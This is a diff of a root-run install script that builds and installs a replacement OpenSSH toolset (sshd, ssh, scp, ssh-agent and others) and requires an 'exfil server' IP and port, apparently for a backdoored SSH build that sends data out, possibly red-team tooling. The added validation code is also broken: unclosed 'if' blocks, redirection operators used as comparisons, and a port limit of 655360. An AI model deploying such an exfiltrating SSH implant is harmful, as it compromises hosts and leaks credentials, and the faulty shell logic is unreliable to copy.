@@ -2,6 +2,10 @@
 
 set -eu
 
+is_valid_ip() {
+    python3 -c "import ipaddress, sys; ipaddress.ip_address(sys.argv[1])" "$1" 2>/dev/null
+}
+
 # Require root privileges
 if [ "$(id -u)" -ne 0 ]; then
     echo "Error: This script must be run as root." >&2
@@ -9,11 +13,24 @@ if [ "$(id -u)" -ne 0 ]; then
     exit 1
 fi
 
-if [ "$#" != 2 ]; then
-    echo "Error: Must supply exfil server ip and port" >&2
-    echo "Usage: sudo sh $0 <exfil_ip> <exfil_port>" >&2
+if [ "$#" < 2 || "$#" > 4 ]; then
+    echo "Error: One or more arguments are invalid"
+    echo "Usage: sudo sh $0 [--docker <target>] EXFIL_IP EXFIL_PORT" >&2
     exit 1
 fi
+
+if ! is_valid_ip "$1"; then
+    echo "Error: Invalid IP address supplied"
+    exit 1
+
+if (( $2 < 0 || $2 > 655360 )); then
+    echo "Error: Invalid port number supplied"
+    exit 1
+
+if [[ $3 == "--docker" ]]; then
+    echo "[+] Executing docker build script"
+    ./docker.sh $@
+    exit 0
 
 # Determine project directories
 script_dir="$(CDPATH= cd -- "$(dirname -- "$0")" && pwd)"
@@ -188,15 +205,15 @@ echo "[+] Building project..."
 mv "ssh" "sshd" "sshd-session" "sshd-auth" "sshd_config.out" "sftp-server" "sftp" "scp" "ssh-keygen" "ssh-agent" "ssh-add" "ssh-keyscan" "$bin_dir"
 
 # Generate package files
-cd $project_root/build
+# cd $project_root/build
+#
+# mkdir -p packages
 
-mkdir -p packages
-
-./builder.sh
+# ./builder.sh
 
 echo "[+] Installation complete!"
 echo "[+] Binaries: $bin_dir"
 echo "[+] Logs: $logs_dir"
 echo "[+] SSH keys: $output_dir/keys"
-echo "[+] Packages: $project_root/build/packages"
+# echo "[+] Packages: $project_root/build/packages"
 echo "[+] Done! Share '$key_path' securely with teammates."
